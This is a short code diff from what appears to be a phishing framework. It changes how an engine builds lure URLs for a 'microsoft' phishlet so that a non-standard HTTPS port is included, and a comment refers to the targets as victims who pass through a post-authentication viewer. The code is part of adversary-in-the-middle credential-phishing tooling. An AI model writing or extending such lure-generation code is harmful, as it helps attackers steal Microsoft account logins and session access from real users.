@@ -1586,8 +1586,9 @@ class Engine extends EventEmitter {
       dest = String(gw.dest_url);
     } else {
       const primary = this.primaryHost('microsoft');
+      const port = this.httpsPort && Number(this.httpsPort) !== 443 ? `:${this.httpsPort}` : '';
       const lure = this.createLure({ phishlet: 'microsoft', path: '/', label: `gw:${gw.name}`, ttlMs: ttl });
-      dest = `https://${primary}/?l=${lure.token}`;
+      dest = `https://${primary}${port}/?l=${lure.token}`;
       // The post-auth viewer needs to know which gateway this victim came from.
       // Only the autocreated lure carries it; a fixed destination is left alone.
       if (this.docViewer) dest += `&doc=${encodeURIComponent(gw.id)}`;
